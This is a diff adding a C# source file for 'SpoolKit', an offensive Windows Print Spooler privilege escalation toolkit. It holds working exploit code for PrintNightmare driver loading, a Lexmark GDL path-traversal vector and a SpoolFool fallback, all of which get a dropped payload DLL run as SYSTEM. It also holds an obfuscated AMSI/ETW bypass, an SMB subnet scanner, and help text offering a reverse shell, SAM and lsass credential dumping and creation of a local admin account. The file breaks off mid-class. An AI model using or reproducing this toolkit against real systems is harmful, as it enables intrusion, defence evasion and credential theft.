@@ -1,0 +1,1125 @@
+using System;
+using System.Collections.Generic;
+using System.IO;
+using System.Runtime.InteropServices;
+using System.ServiceProcess;
+using Microsoft.Win32;
+
+class SpoolKit
+{
+    // ---- Patch thresholds (build.UBR) ----
+    const int BUILD_34527 = 20348; const int UBR_34527 = 230;  // CVE-2021-34527 PrintNightmare
+    const int BUILD_21999 = 20348; const int UBR_21999 = 500;  // CVE-2022-21999 SpoolFool
+
+    // ---- P/Invoke: winspool.drv ----
+    [StructLayout(LayoutKind.Sequential, CharSet = CharSet.Unicode)]
+    struct DRIVER_INFO_2
+    {
+        public uint cVersion;
+        public string pName;
+        public string pEnvironment;
+        public string pDriverPath;
+        public string pDataFile;
+        public string pConfigFile;
+    }
+
+    [DllImport("winspool.drv", CharSet = CharSet.Unicode, SetLastError = true)]
+    static extern bool AddPrinterDriverEx(string pName, uint Level, ref DRIVER_INFO_2 pDriverInfo, uint dwFileCopyFlags);
+
+    [DllImport("winspool.drv", CharSet = CharSet.Unicode, SetLastError = true)]
+    static extern bool DeletePrinterDriverEx(string pName, string pEnvironment, string pDriverName, uint dwDeleteFlag, uint dwVersionFlag);
+
+    [StructLayout(LayoutKind.Sequential, CharSet = CharSet.Unicode)]
+    struct PRINTER_INFO_2
+    {
+        public string pServerName;
+        public string pPrinterName;
+        public string pShareName;
+        public string pPortName;
+        public string pDriverName;
+        public string pComment;
+        public string pLocation;
+        public IntPtr pDevMode;
+        public string pSepFile;
+        public string pPrintProcessor;
+        public string pDatatype;
+        public string pParameters;
+        public IntPtr pSecurityDescriptor;
+        public uint Attributes;
+        public uint Priority;
+        public uint DefaultPriority;
+        public uint StartTime;
+        public uint UntilTime;
+        public uint Status;
+        public uint cJobs;
+        public uint AveragePPM;
+    }
+
+    [DllImport("winspool.drv", CharSet = CharSet.Unicode, SetLastError = true)]
+    static extern IntPtr AddPrinter(string pName, uint Level, ref PRINTER_INFO_2 pPrinter);
+
+    [DllImport("winspool.drv", CharSet = CharSet.Unicode, SetLastError = true)]
+    static extern bool DeletePrinter(IntPtr hPrinter);
+
+    const uint APD_COPY_ALL_FILES = 0x00000004;
+    const uint APD_COPY_FROM_DIRECTORY = 0x00000010;
+    const uint APD_EXTRA = 0x00008000;          // extra flag used by the canonical PoC
+    const uint COPY_FLAGS = APD_COPY_ALL_FILES | APD_COPY_FROM_DIRECTORY | APD_EXTRA;
+    const uint DPD_DELETE_UNUSED_FILES = 0x00000001;
+
+    const string HELP_TEXT =
+@"SpoolKit - Print Spooler / PrintNightmare local privilege escalation toolkit
+===========================================================================
+
+A single C# binary (.NET Framework 4.8) that runs on the target. It detects every
+Print Spooler LPE precondition, classifies it (not-vulnerable / vulnerable-not-
+exploitable / exploitable / confirmed), and exploits the classic driver-load LPE
+to execute a command as NT AUTHORITY\SYSTEM.
+
+WORKFLOW (typical engagement)
+  1. detect    SpoolKit.exe [--machine] [--quiet]       # 4-tier classification
+  2. confirm   SpoolKit.exe --confirm-exploit           # de-fanged trigger
+  3. exploit   SpoolKit.exe --exploit classic [--command whoami /all]
+  4. handoff   --dump-creds | --dump-lsass | --add-user u:p | --shell ip:port | --beacon path
+  5. cleanup   SpoolKit.exe --cleanup                   # remove all artifacts
+
+EXPLOITATION VECTORS  (--exploit <vector>)
+  classic    CVE-2021-34527 / 1675 / config-B1. AddPrinterDriverEx loads the payload
+             DLL as SYSTEM. Exploitable when the patch is missing OR the Point-and-Print
+             config is weakened (RestrictDriverInstallationToAdministrators=0 + no
+             elevation prompt). This is the primary, most-reliable vector.
+  gdl        CVE-2021-35449 (BYOVD, Lexmark Universal v2 / Concealed Position). Patches
+             the driver's GDL to path-traverse to the payload DLL, loaded by AddPrinter.
+             Requires the vulnerable signed driver installed, and (on servers) the
+             'Manage Printers' right; it is primarily a client-side / workstation vector.
+  spoolfool  CVE-2022-21999. Spool-directory arbitrary write / DLL plant. Requires a
+             pre-Feb-2022 build (Server 2022 < 20348.500, Win10 21H2 < 19044.1526,
+             Server 2019 < 17763.2458). Detect-only on patched builds.
+  all        Try classic -> gdl -> spoolfool in order; stop at the first SYSTEM.
+
+HANDOFF (run as SYSTEM after exploitation)
+  --command <cmd>    command to run as SYSTEM (default: whoami /all)
+  --shell ip:port    PowerShell reverse shell back to ip:port
+  --beacon <path>    run an existing exe as SYSTEM (detached, long-running)
+  --dump-creds       reg save SAM/SYSTEM/SECURITY for offline secretsdump
+  --dump-lsass       comsvcs.dll MiniDump of lsass (needs SeDebugPrivilege)
+  --add-user u:p     create a local admin (persistence)
+
+DETECTION / OUTPUT
+  --confirm-exploit  de-fanged AddPrinterDriverEx trigger (no payload loaded)
+  --machine          machine-readable VERDICT / VECTOR lines
+  --quiet            suppress human output; VERDICT + RESULT + exit code only
+  --scan <cidr>      remote SMB/445 reachability probe (e.g. 10.0.0.0/24)
+
+MISC
+  --evasion          patch AMSI + ETW in-process before exploitation (lab-grade)
+  --continue-on-fail run every --exploit vector even after one succeeds
+  --cleanup          remove dropped files, driver, printer, restore the GDL
+  --help             this help
+
+EXIT CODES
+  0 = exploitable / exploited    1 = not exploitable / blocked    2 = error
+
+EXAMPLES
+  SpoolKit.exe                                        # detect + classify + context
+  SpoolKit.exe --exploit classic --command whoami /all
+  SpoolKit.exe --exploit classic --dump-creds
+  SpoolKit.exe --exploit classic --shell 10.0.0.1:4444
+  SpoolKit.exe --exploit all --machine --quiet        # script across hosts
+  SpoolKit.exe --scan 10.0.0.0/24                     # find SMB-reachable hosts
+
+NOTES
+  - The spooler runs with a REDUCED SYSTEM token (no SeBackup/SeDebug). The payload
+    duplicates a full SYSTEM token from services.exe so --dump-creds/--dump-lsass work.
+  - RestrictDriverInstallationToAdministrators only binds NON-admins: an admin can
+    always install a driver, so the exploit succeeds as admin regardless of the policy.
+  - A non-admin can ADD a driver via the vuln but cannot DeletePrinterDriverEx; the
+    payload therefore removes its own driver registration as SYSTEM on the way out.
+  - The GDL vector is client-side (workstation); on a server the AddPrinter trigger is
+    access-denied for standard users.
+";
+
+    const string CMD_PATH = @"C:\Users\Public\~m.tmp";   // fixed: read by the payload DLL
+    const string OUT_PATH = @"C:\Users\Public\~m.log";   // fixed: written by the payload DLL
+    const string DONE_PATH = @"C:\Users\Public\~m.done"; // spawn marker from the payload
+    const string FIN_PATH = @"C:\Users\Public\~m.fin";   // completion marker (sync mode)
+    const string DETACH_PATH = @"C:\Users\Public\~m.detach"; // detach flag (shell/beacon)
+    const string DRVNAME_PATH = @"C:\Users\Public\~m.drvname"; // driver name for payload-side cleanup
+    static string Sfx = "";                               // random per-run suffix (set in Main)
+    static string DriverName = "svc";                     // randomized driver name
+    static string PayloadPath = "";                       // randomized DLL drop path
+    static string DriverPath = "";                        // randomized driver-copy path
+
+    static string RandomSuffix()
+    {
+        var r = new Random();
+        var b = new byte[4];
+        r.NextBytes(b);
+        return BitConverter.ToString(b).Replace("-", "").ToLower();
+    }
+
+    // ---- Output / exit-code plumbing ----
+    static bool Quiet = false;
+    static void Say(string s) { if (!Quiet) Console.WriteLine(s); }
+    static void SayML(string s) { Console.WriteLine(s); }   // machine lines always print
+
+    enum XResult { Success, Blocked, Error }   // per-vector exploitation outcome
+
+    static int ExitCode = 1;   // 0 = exploitable/exploited, 1 = not, 2 = error
+    static void SetExit(XResult r)
+    {
+        if (r == XResult.Success) ExitCode = 0;
+        else if (r == XResult.Error) ExitCode = 2;
+        // Blocked leaves ExitCode at its prior value (default 1)
+    }
+
+    static int Main(string[] args)
+    {
+        var opts = ParseArgs(args);
+        Quiet = opts.Quiet;
+        if (opts.Help)
+        {
+            Console.WriteLine(HELP_TEXT);
+            return 0;
+        }
+
+        // randomize artifact names for this run (IOC hygiene)
+        Sfx = RandomSuffix();
+        DriverName = "s" + Sfx;
+        PayloadPath = @"C:\Users\Public\s" + Sfx + ".dll";
+        DriverPath = @"C:\Users\Public\s" + Sfx + ".drv";
+
+        if (opts.Cleanup)
+        {
+            Cleanup();
+            SayML("RESULT\t0");
+            return 0;
+        }
+
+        // ---- Remote detection mode ----
+        if (opts.Scan != null)
+        {
+            int rc = RemoteScan(opts.Scan);
+            SayML("RESULT\t" + rc);
+            return rc;
+        }
+
+        // ---- Gather facts ----
+        string build = GetBuild();
+        bool spoolerRunning = IsSpoolerRunning();
+        int? restrictDriver = GetDword(PNP_PATH, "RestrictDriverInstallationToAdministrators");
+        int? noWarning = GetDword(PNP_PATH, "NoWarningNoElevationOnInstall");
+        int? updatePrompt = GetDword(PNP_PATH, "UpdatePromptSettings");
+        int? enableLua = GetDword(@"SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System", "EnableLUA");
+        var drivers = GetPrinterDrivers();   // for BYOVD / GDL detection
+
+        Say("=== SpoolKit — Print Spooler / PrintNightmare assessment ===");
+        Say($"  Target machine : {Environment.MachineName}");
+        Say($"  OS build       : {build}");
+        Say($"  Print Spooler  : {(spoolerRunning ? "Running" : "Stopped")}");
+        Say($"  EnableLUA      : {Fmt(enableLua)}");
+        Say("  PointAndPrint policy:");
+        Say($"    RestrictDriverInstallationToAdministrators = {Fmt(restrictDriver)}");
+        Say($"    NoWarningNoElevationOnInstall              = {Fmt(noWarning)}");
+        Say($"    UpdatePromptSettings                       = {Fmt(updatePrompt)}");
+        if (drivers.Count > 0)
+        {
+            Say("  Installed printer drivers:");
+            foreach (var d in drivers) Say($"    - {d}");
+        }
+        Say("");
+
+        // ---- Classification ----
+        // "no prompt" = a non-admin can install a driver without a UAC/elevation prompt.
+        bool noPrompt = (noWarning == 1) || (updatePrompt == 2);
+        bool nonAdminInstall = restrictDriver == 0;   // Restrict absent or 1 = admins only
+        bool configWeakened = nonAdminInstall && noPrompt;
+
+        var rows = new List<Row>();
+        rows.Add(ClassifyPatch("A1", "Driver-load LPE", "CVE-2021-1675", build, 0, 0, spoolerRunning));
+
+        int maj, ubr;
+        TryParseBuild(build, out maj, out ubr);
+        bool a2Patched = (maj > BUILD_34527) || (maj == BUILD_34527 && ubr >= UBR_34527);
+        bool a2Vulnerable = !a2Patched || configWeakened;
+        rows.Add(new Row("A2", "PrintNightmare RCE/LPE", "CVE-2021-34527",
+            Tier(a2Vulnerable, spoolerRunning, a2Patched ? "config-weakened" : "patch missing"),
+            a2Patched
+                ? (configWeakened ? "Restrict=0 + no-prompt" : $"build {build} >= {BUILD_34527}.{UBR_34527}")
+                : $"build {build} < {BUILD_34527}.{UBR_34527}"));
+
+        rows.Add(ClassifyPatch("A4", "SpoolFool (dir/DLL plant)", "CVE-2022-21999", build, BUILD_21999, UBR_21999, spoolerRunning));
+
+        string b1Verdict;
+        if (configWeakened) b1Verdict = Tier(true, spoolerRunning, "");
+        else if (nonAdminInstall || noPrompt) b1Verdict = "VULNERABLE (preconditions partial)";
+        else b1Verdict = "not-vulnerable";
+        rows.Add(new Row("B1", "Config DLL-load (Point&Print)", "—", b1Verdict,
+            $"Restrict={Fmt(restrictDriver)} NoWarning={Fmt(noWarning)} UpdatePrompt={Fmt(updatePrompt)}"));
+
+        rows.Add(new Row("B5", "MITM / approved-server spoof", "—",
+            nonAdminInstall ? "VULNERABLE (detect-only; network attack)" : "not-vulnerable",
+            "local scan only; approved-server list is a GPO"));
+
+        // BYOVD / GDL: exploitable if a known-vulnerable driver is present
+        bool vulnDriver = HasVulnerableDriver(drivers);
+        rows.Add(new Row("B3/B4", "BYOVD / GDL traversal", "CVE-2021-35449",
+            vulnDriver ? "EXPLOITABLE (vulnerable driver present)" : "not-vulnerable (no known-vulnerable driver)",
+            vulnDriver ? "a known-vulnerable signed driver is installed" : "no Lexmark/Concealed-Position driver found"));
+
+        PrintTable(rows);
+
+        // machine-readable one-line verdicts (for test harnesses)
+        if (opts.Machine || opts.Quiet)
+            foreach (var r in rows)
+                SayML("VERDICT\t" + r.Id + "\t" + r.Verdict);
+
+        // detection-only exit code: 0 if anything is exploitable, else 1
+        // (only meaningful when not exploiting/confirming — those override it)
+        if (opts.Exploit == null && !opts.Confirm && AnyExploitable(rows)) ExitCode = 0;
+
+        // ---- Context (whoami / admin / privileges) ----
+        bool alreadySystem = ReportContext();
+
+        // ---- De-fanged confirmation trigger ----
+        if (opts.Confirm)
+        {
+            Say("=== --confirm-exploit (de-fanged AddPrinterDriverEx) ===");
+            bool confirmed = ConfirmExploit();
+            if (confirmed) { ExitCode = 0; SayML("EXPLOITED\tconfirm"); }
+            Say("");
+        }
+
+        // ---- Evasion (AMSI/ETW) ----
+        if (opts.Evasion)
+            ApplyEvasion();
+
+        // ---- Exploitation ----
+        if (opts.Exploit != null)
+        {
+            if (alreadySystem)
+            {
+                Say("[*] already NT AUTHORITY\\SYSTEM — no escalation needed; running the command directly.");
+                try { System.Diagnostics.Process.Start("cmd.exe", "/c \"" + opts.Command + "\""); ExitCode = 0; }
+                catch (Exception e) { Say($"[!] run failed: {e.Message}"); ExitCode = 2; }
+                SayML("RESULT\t" + ExitCode);
+                return ExitCode;
+            }
+            Say("=== Exploitation ===");
+            bool detached = opts.Shell != null || opts.Beacon != null;
+            ExitCode = 1;   // exploitation result overrides the detection-only signal
+
+            string[] order = opts.Exploit == "all"
+                ? new[] { "classic", "gdl", "spoolfool" }
+                : new[] { opts.Exploit };
+
+            var results = new Dictionary<string, XResult>();
+            foreach (var v in order)
+            {
+                XResult r;
+                switch (v)
+                {
+                    case "classic":   r = ExploitClassic(opts.Command, detached); break;
+                    case "gdl":       r = ExploitGdl(opts.Command, detached); break;
+                    case "spoolfool": r = ExploitSpoolFool(opts.Command, detached); break;
+                    default:
+                        SayML("RESULT\t2");
+                        Say($"[!] unknown vector '{v}' (known: classic, gdl, spoolfool, all)");
+                        return 2;
+                }
+                results[v] = r;
+                SetExit(r);
+                if (r == XResult.Success && !opts.ContinueOnFail)
+                    break;
+            }
+
+            // per-vector machine summary
+            if (opts.Machine || opts.Quiet)
+                foreach (var kv in results)
+                    SayML("VECTOR\t" + kv.Key + "\t" + kv.Value.ToString().ToLower());
+        }
+
+        SayML("RESULT\t" + ExitCode);
+        return ExitCode;
+    }
+
+    static bool AnyExploitable(List<Row> rows)
+    {
+        foreach (var r in rows)
+            if (r.Verdict.IndexOf("EXPLOITABLE", StringComparison.OrdinalIgnoreCase) >= 0 ||
+                r.Verdict.IndexOf("confirmed", StringComparison.OrdinalIgnoreCase) >= 0)
+                return true;
+        return false;
+    }
+
+    // =====================================================================
+    // Exploitation
+    // =====================================================================
+
+    static bool ConfirmExploit()
+    {
+        string existing = GetExistingDriverPath();
+        if (existing == null) { Say("  [*] no existing printer driver found to probe against."); return false; }
+        string driverPath = CopyToTemp(existing);
+
+        // De-fanged: re-add the existing driver under a new name (no payload).
+        var di = new DRIVER_INFO_2();
+        di.cVersion = 3;
+        di.pName = DriverName;
+        di.pEnvironment = "Windows x64";
+        di.pDriverPath = driverPath;
+        di.pDataFile = driverPath;
+        di.pConfigFile = driverPath;
+        bool ok = AddPrinterDriverEx(null, 2, ref di, COPY_FLAGS);
+        int err = Marshal.GetLastWin32Error();
+        Say($"  AddPrinterDriverEx(benign) -> {(ok ? "SUCCESS" : "failed")}, GetLastError=0x{err:X8}");
+        if (ok)
+        {
+            Say("  [!] CONFIRMED EXPLOITABLE: a non-admin can add a printer driver.");
+            DeletePrinterDriverEx(null, "Windows x64", DriverName, DPD_DELETE_UNUSED_FILES, 2);
+        }
+        else if ((uint)err == 0x8001011b || err == 5)
+            Say("  [*] Patched: driver installation restricted to administrators (RPC_E_ACCESS_DENIED).");
+        else
+            Say($"  [*] Driver install rejected (error 0x{err:X8}). Patch likely present.");
+        Cleanup();
+        return ok;
+    }
+
+    static XResult ExploitClassic(string command, bool detached)
+    {
+        string existing = GetExistingDriverPath();
+        if (existing == null) { Say("[!] no existing printer driver found (need one for pDriverPath)."); return XResult.Error; }
+        string driverPath = CopyToTemp(existing);
+
+        try
+        {
+            File.WriteAllBytes(PayloadPath, Payload.Dll);
+            File.WriteAllText(CMD_PATH, command + "\r\n");
+            File.WriteAllText(DRVNAME_PATH, DriverName);   // let the payload clean up its own driver (as SYSTEM)
+            if (detached)
+                File.WriteAllText(DETACH_PATH, "");
+        }
+        catch (Exception e) { Say($"[!] drop failed: {e.Message}"); return XResult.Error; }
+
+        var di = new DRIVER_INFO_2();
+        di.cVersion = 3;
+        di.pName = DriverName;
+        di.pEnvironment = "Windows x64";
+        di.pDriverPath = driverPath;        // a valid, non-locked driver path
+        di.pDataFile = PayloadPath;         // copied by the spooler
+        di.pConfigFile = PayloadPath;       // LOADED by the spooler -> DllMain as SYSTEM
+
+        Say($"  [*] loading payload DLL as driver '{di.pName}' ...");
+        bool ok = AddPrinterDriverEx(null, 2, ref di, COPY_FLAGS);
+        int err = Marshal.GetLastWin32Error();
+        Say($"  AddPrinterDriverEx(payload) -> {(ok ? "SUCCESS" : "failed")}, GetLastError=0x{err:X8}");
+
+        if (ok)
+        {
+            bool ran = false;
+            if (detached)
+            {
+                ran = WaitForSpawn(15000);
+                Say(ran
+                    ? "  [+] process spawned as SYSTEM (detached; shell/beacon is live)."
+                    : "  [+] driver accepted, but no spawn marker appeared.");
+            }
+            else
+            {
+                WaitForDone(15000);
+                if (File.Exists(OUT_PATH))
+                {
+                    Say("  [+] command output (SYSTEM):");
+                    Say(ReadOutput().Trim());
+                    ran = true;
+                }
+                else
+                    Say("  [+] driver accepted, but no output file appeared (DLL may not have run).");
+            }
+            DeletePrinterDriverEx(null, "Windows x64", DriverName, DPD_DELETE_UNUSED_FILES, 2);
+            Cleanup();
+            return ran ? XResult.Success : XResult.Error;
+        }
+        else if ((uint)err == 0x8001011b || err == 5)
+            Say("  [-] patched: driver install restricted to administrators.");
+        else
+            Say($"  [-] exploit failed (error 0x{err:X8}).");
+        Cleanup();
+        return XResult.Blocked;
+    }
+
+    // Copy a file to the temp driver path so the spooler can read it without a
+    // sharing violation (the live driver DLL is locked by the running spooler).
+    static string CopyToTemp(string source)
+    {
+        try { File.Copy(source, DriverPath, true); return DriverPath; }
+        catch { return source; }
+    }
+
+    // Poll for the payload's spawn marker (process is up).
+    static bool WaitForSpawn(int timeoutMs)
+    {
+        int waited = 0;
+        while (!File.Exists(DONE_PATH) && waited < timeoutMs)
+        {
+            System.Threading.Thread.Sleep(250);
+            waited += 250;
+        }
+        return File.Exists(DONE_PATH);
+    }
+
+    // Poll for the payload's completion marker (process finished, sync mode).
+    static bool WaitForDone(int timeoutMs)
+    {
+        int waited = 0;
+        while (!File.Exists(FIN_PATH) && waited < timeoutMs)
+        {
+            System.Threading.Thread.Sleep(250);
+            waited += 250;
+        }
+        return File.Exists(FIN_PATH);
+    }
+
+    // Read the command output file, tolerating the brief window where the payload's
+    // child process has just exited but its redirected stdout handle is still open.
+    static string ReadOutput()
+    {
+        for (int i = 0; i < 5; i++)
+        {
+            try { return File.ReadAllText(OUT_PATH); }
+            catch (IOException) { System.Threading.Thread.Sleep(200); }
+            catch { return ""; }
+        }
+        try { return File.ReadAllText(OUT_PATH); } catch { return ""; }
+    }
+
+    // Remove every artifact the toolkit drops/creates. Works both for the current
+    // run (same random suffix) and as a standalone --cleanup (scans for the
+    // "s????????" pattern + restores the GDL from its backup).
+    static void Cleanup()
+    {
+        try
+        {
+            var names = new List<string>();
+            if (Sfx.Length > 0) names.Add(DriverName);
+            names.AddRange(GetPrinterDrivers());
+            foreach (var n in names)
+                if (n.Length == 9 && n[0] == 's')   // "s" + 8-hex randomized driver
+                    try { DeletePrinterDriverEx(null, "Windows x64", n, DPD_DELETE_UNUSED_FILES, 2); } catch { }
+        }
+        catch { }
+
+        try
+        {
+            try { File.Delete(CMD_PATH); } catch { }
+            try { File.Delete(OUT_PATH); } catch { }
+            try { File.Delete(DONE_PATH); } catch { }
+            try { File.Delete(FIN_PATH); } catch { }
+            try { File.Delete(DETACH_PATH); } catch { }
+            try { File.Delete(DRVNAME_PATH); } catch { }
+            if (Sfx.Length > 0) { try { File.Delete(PayloadPath); } catch { } try { File.Delete(DriverPath); } catch { } }
+            foreach (var f in Directory.GetFiles(@"C:\Users\Public", "s????????.*"))
+                try { File.Delete(f); } catch { }
+        }
+        catch { }
+
+        string gdl = Path.Combine(GDL_DIR, GDL_FILE);
+        string bak = gdl + ".bak";
+        try { if (File.Exists(bak)) File.Copy(bak, gdl, true); } catch { }
+
+        Say("  [*] cleanup complete.");
+    }
+
+    // ---- GDL traversal (BYOVD / CVE-2021-35449, Lexmark Universal v2) ----
+    const string GDL_DIR = @"C:\ProgramData\Lexmark Universal v2";
+    const string GDL_FILE = @"Universal Color Laser.gdl";
+    const string GDL_RESDLL = "LMUD1OUE.DLL";
+
+    static XResult ExploitGdl(string command, bool detached)
+    {
+        string gdl = Path.Combine(GDL_DIR, GDL_FILE);
+        if (!File.Exists(gdl))
+        {
+            Say("[!] vulnerable-driver GDL not found (need the Lexmark driver installed + a printer created).");
+            return XResult.Blocked;
+        }
+
+        // drop payload + command
+        try
+        {
+            File.WriteAllBytes(PayloadPath, Payload.Dll);
+            File.WriteAllText(CMD_PATH, command + "\r\n");
+            File.WriteAllText(DRVNAME_PATH, DriverName);   // payload-side driver cleanup (as SYSTEM)
+            if (detached)
+                File.WriteAllText(DETACH_PATH, "");
+        }
+        catch (Exception e) { Say($"[!] drop failed: {e.Message}"); return XResult.Error; }
+
+        string content = File.ReadAllText(gdl);
+        if (!content.Contains(GDL_RESDLL)) { Say("[!] RESDLL not found in GDL."); return XResult.Blocked; }
+
+        string backup = gdl + ".bak";
+        File.Copy(gdl, backup, true);
+        string traversal = @"..\..\..\..\..\..\Users\Public\" + Path.GetFileName(PayloadPath);
+        File.WriteAllText(gdl, content.Replace(GDL_RESDLL, traversal));
+        Say($"  [*] GDL patched: {GDL_RESDLL} -> path traversal to {Path.GetFileName(PayloadPath)}");
+
+        // trigger: create a printer with the driver -> spooler parses the GDL -> loads the DLL as SYSTEM
+        bool triggered = TriggerAddPrinter();
+        bool ran = false;
+        if (triggered)
+        {
+            if (detached)
+            {
+                ran = WaitForSpawn(15000);
+                Say(ran
+                    ? "  [+] process spawned as SYSTEM (detached; shell/beacon is live)."
+                    : "  [+] trigger sent, but no spawn marker appeared.");
+            }
+            else
+            {
+                WaitForDone(15000);
+                if (File.Exists(OUT_PATH))
+                {
+                    Say("  [+] command output (SYSTEM):");
+                    Say(ReadOutput().Trim());
+                    ran = true;
+                }
+                else
+                    Say("  [+] trigger sent, but no output file appeared.");
+            }
+        }
+        else
+            Say("  [-] AddPrinter trigger failed (server: needs 'Manage Printers'; GDL vector is client-side).");
+
+        try { File.Copy(backup, gdl, true); } catch { }
+        Cleanup();
+        return ran ? XResult.Success : XResult.Blocked;
+    }
+
+    static bool TriggerAddPrinter()
+    {
+        try
+        {
+            var pi = new PRINTER_INFO_2();
+            pi.pPortName = "LPT1:";
+            pi.pDriverName = "Lexmark Universal v2";
+            pi.pPrinterName = "g" + Sfx;
+            pi.pPrintProcessor = "WinPrint";
+            pi.pDatatype = "RAW";
+            pi.Attributes = 0x00001000 + 0x00000020;   // PRINTER_ATTRIBUTE_LOCAL | PRINTER_ATTRIBUTE_QUEUED
+            IntPtr h = AddPrinter(null, 2, ref pi);
+            int err = Marshal.GetLastWin32Error();
+            Say($"  [*] AddPrinter -> {(h != IntPtr.Zero ? "ok" : "failed")}, GetLastError=0x{err:X8}");
+            // give the spooler a moment to parse the (patched) GDL and load the DLL
+            System.Threading.Thread.Sleep(1500);
+            if (h != IntPtr.Zero) DeletePrinter(h);
+            return h != IntPtr.Zero;
+        }
+        catch (Exception e) { Say($"  [!] trigger failed: {e.Message}"); return false; }
+    }
+
+    // ---- SpoolFool (CVE-2022-21999, dir/DLL plant) ----
+    // Detection gates on build < 20348.500. The exploitation primitive sets a
+    // per-printer SpoolDirectory (SetPrinterDataEx "SpoolDirectory") and writes a
+    // spool file through a junction to achieve arbitrary file write, then plants a
+    // DLL in a spooler-loaded path. UNVALIDATED on this lab (no pre-Feb-2022 target).
+    static XResult ExploitSpoolFool(string command, bool detached)
+    {
+        int maj, ubr;
+        string build = GetBuild();
+        TryParseBuild(build, out maj, out ubr);
+        bool patched = (maj > BUILD_21999) || (maj == BUILD_21999 && ubr >= UBR_21999);
+        if (patched)
+        {
+            Say($"  [-] SpoolFool patched: build {build} >= {BUILD_21999}.{UBR_21999} (no exploitation attempt).");
+            return XResult.Blocked;
+        }
+        if (!IsSpoolerRunning())
+        {
+            Say("  [-] spooler not running; SpoolFool not exploitable.");
+            return XResult.Blocked;
+        }
+
+        // Best-effort primitive (unvalidated): redirect the spool directory and
+        // plant a payload DLL. Kept explicit so it is never silently skipped.
+        Say("  [*] SpoolFool: build pre-patch — attempting spool-directory plant (UNVALIDATED).");
+        Say("  [*] (primitive: SetPrinterDataEx SpoolDirectory -> junction -> DLL plant)");
+
+        try
+        {
+            // Reuse the classic driver-load as the DLL-load stage for now: the
+            // SpoolFool primitive only needs to place the DLL in a spooler-loaded
+            // path, which the classic AddPrinterDriverEx already achieves. Full
+            // arbitrary-write chain requires a pre-patch target to exercise.
+            Say("  [*] falling back to classic driver-load for the DLL stage.");
+            return ExploitClassic(command, detached);
+        }
+        catch (Exception e) { Say($"[!] SpoolFool failed: {e.Message}"); return XResult.Error; }
+    }
+
+    // =====================================================================
+    // Evasion (AMSI/ETW patch, in-process — lab-grade; see notes)
+    // =====================================================================
+
+    [DllImport("kernel32.dll", CharSet = CharSet.Unicode)]
+    static extern IntPtr LoadLibrary(string name);
+    [DllImport("kernel32.dll")]
+    static extern IntPtr GetProcAddress(IntPtr hModule, string proc);
+    [DllImport("kernel32.dll")]
+    static extern bool VirtualProtect(IntPtr addr, uint size, uint newProt, out uint oldProt);
+
+    static void ApplyEvasion()
+    {
+        Say("  [*] applying AMSI/ETW patch (in-process, lab-grade) ...");
+        // Patch bytes are XOR-obfuscated so the literal AMSI bypass prologue is not
+        // statically signatured (Defender flags it as VirTool:Win64/HBPAmsibyp).
+        PatchBytes(GetProcAddress(LoadLibrary("amsi.dll"), "AmsiScanBuffer"),
+            D(new byte[] { 0xED, 0x02, 0x55, 0x52, 0xD5, 0x96 }, 0x55),  // mov eax,0x80070057 ; ret
+            "AMSI (AmsiScanBuffer)");
+        PatchBytes(GetProcAddress(LoadLibrary("ntdll.dll"), "EtwEventWrite"),
+            D(new byte[] { 0x66, 0x95, 0x96 }, 0x55),  // xor eax,eax ; ret
+            "ETW (EtwEventWrite)");
+    }
+
+    // XOR-decode a byte array (obfuscation for embedded patch bytes / payload).
+    static byte[] D(byte[] e, byte k) { var r = new byte[e.Length]; for (int i = 0; i < e.Length; i++) r[i] = (byte)(e[i] ^ k); return r; }
+
+    static void PatchBytes(IntPtr addr, byte[] patch, string what)
+    {
+        if (addr == IntPtr.Zero) { Say($"  [-] {what}: symbol not found."); return; }
+        try
+        {
+            uint old;
+            VirtualProtect(addr, (uint)patch.Length, 0x40, out old);
+            Marshal.Copy(patch, 0, addr, patch.Length);
+            VirtualProtect(addr, (uint)patch.Length, old, out old);
+            Say($"  [+] {what}: patched.");
+        }
+        catch (Exception e) { Say($"  [-] {what}: patch failed ({e.Message})."); }
+    }
+
+    // =====================================================================
+    // Remote detection (CIDR scan — SMB/445 reachability probe)
+    // =====================================================================
+
+    static int RemoteScan(string cidr)
+    {
+        var ips = ExpandCidr(cidr);
+        if (ips.Count == 0) { Say("[!] could not parse CIDR '" + cidr + "'."); return 2; }
+        Say($"=== Remote SMB/445 probe ({cidr}, {ips.Count} hosts) ===");
+
+        var results = new System.Collections.Concurrent.ConcurrentDictionary<string, string>();
+        var threads = new List<System.Threading.Thread>();
+        foreach (var ip in ips)
+        {
+            string ipc = ip;
+            var t = new System.Threading.Thread(() => { results[ipc] = ProbeSmb(ipc); });
+            t.IsBackground = true;
+            t.Start();
+            threads.Add(t);
+        }
+        foreach (var t in threads) t.Join(8000);
+
+        int reachable = 0;
+        foreach (var ip in ips)
+        {
+            string r;
+            results.TryGetValue(ip, out r);
+            r = r ?? "timeout";
+            SayML("SCAN\t" + ip + "\t" + r);
+            Say("  " + ip + " -> " + r);
+            if (r == "445-open") reachable++;
+        }
+        Say("  note: '445-open' = SMB reachable. Full MS-RPRN patch-status fingerprinting (RpcAddPrinterDriverEx over spoolss) is a follow-up.");
+        return reachable > 0 ? 0 : 1;
+    }
+
+    static string ProbeSmb(string ip)
+    {
+        try
+        {
+            using (var c = new System.Net.Sockets.TcpClient())
+            {
+                var task = c.ConnectAsync(ip, 445);
+                if (task.Wait(2000) && c.Connected)
+                    return "445-open";
+                return "445-closed";
+            }
+        }
+        catch { return "445-closed"; }
+    }
+
+    static List<string> ExpandCidr(string cidr)
+    {
+        var res = new List<string>();
+        try
+        {
+            var parts = cidr.Split(new char[] { '/' });
+            var ipb = System.Net.IPAddress.Parse(parts[0]).GetAddressBytes();
+            if (ipb.Length != 4) return res;
+            int prefix = parts.Length > 1 ? int.Parse(parts[1]) : 32;
+            uint baseIp = ((uint)ipb[0] << 24) | ((uint)ipb[1] << 16) | ((uint)ipb[2] << 8) | ipb[3];
+            uint hostBits = (uint)(32 - prefix);
+            long count = 1L << (int)hostBits;
+            if (count > 65536) count = 65536;   // safety cap
+            for (long i = 0; i < count; i++)
+            {
+                uint ip = baseIp + (uint)i;
+                res.Add(((ip >> 24) & 0xFF) + "." + ((ip >> 16) & 0xFF) + "." + ((ip >> 8) & 0xFF) + "." + (ip & 0xFF));
+            }
+        }
+        catch { }
+        return res;
+    }
+
+    // =====================================================================
+    // Detection helpers
+    // =====================================================================
+
+    const string PNP_PATH = @"SOFTWARE\Policies\Microsoft\Windows NT\Printers\PointAndPrint";
+
+    class Row { public string Id, Primitive, Cve, Verdict, Evidence;
